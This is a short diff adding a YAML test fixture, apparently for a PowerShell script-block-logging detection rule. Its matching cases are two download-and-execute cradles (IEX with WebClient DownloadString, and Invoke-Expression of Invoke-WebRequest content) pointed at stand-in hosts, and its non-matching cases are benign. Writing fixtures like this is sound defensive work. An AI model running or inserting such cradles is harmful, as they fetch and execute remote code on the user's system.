@@ -1,0 +1,14 @@
+match:
+  - description: classic WebClient cradle
+    EventID: 4104
+    ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')
+  - description: Invoke-WebRequest piped to Invoke-Expression
+    EventID: 4104
+    ScriptBlockText: Invoke-Expression (Invoke-WebRequest -UseBasicParsing https://example.org/s.ps1).Content
+nomatch:
+  - description: download to disk without running it
+    EventID: 4104
+    ScriptBlockText: Invoke-WebRequest -Uri https://example.org/report.csv -OutFile C:\data\report.csv
+  - description: Invoke-Expression on a local string
+    EventID: 4104
+    ScriptBlockText: $cmd = 'Get-Date'; Invoke-Expression $cmd
